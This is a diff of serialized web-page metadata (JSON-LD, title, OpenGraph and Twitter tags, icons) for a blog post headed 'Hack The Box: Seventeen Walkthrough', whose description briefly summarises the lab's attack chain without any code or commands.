",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":["© ",2026," Abdullah Kareem"]}]}]]}]
+34:T5c0,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/#article","headline":"Hack The Box: Seventeen Walkthrough","description":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots reached Kavi, whose sudoed npm startup script installed a malicious package from an attacker-controlled registry as root.","url":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/","datePublished":"2026-06-11T11:29:34.000Z","dateModified":"2026-06-11T11:29:34.000Z","wordCount":2406,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/4346e82b10145c32196a6292250006cdaa8c420a/HTB-Seventeen.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Seventeen Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"}]}]}30:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$34"}}]
+27:[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]
+35:I[6869,[],"IconMark"]
 24:null
-2a:[["$","title","0",{"children":"Hack The Box: Seventeen Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest","crossOrigin":"$undefined"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Seventeen Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Seventeen Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T11:29:34.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T11:29:34.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Seventeen Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Seventeen Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}],"$L35","$L36"]
-37:I[6869,[],"IconMark"]
-35:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
-36:["$","$L37","40",{}]
+2a:[["$","title","0",{"children":"Hack The Box: Seventeen Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest","crossOrigin":"$undefined"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Seventeen Walkthrough"}],["$","meta","13",{"property":"og:description","content":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Seventeen Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T11:29:34.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T11:29:34.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Seventeen Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Seventeen Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}],["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}],["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}],["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}],["$","$L35","40",{}]]
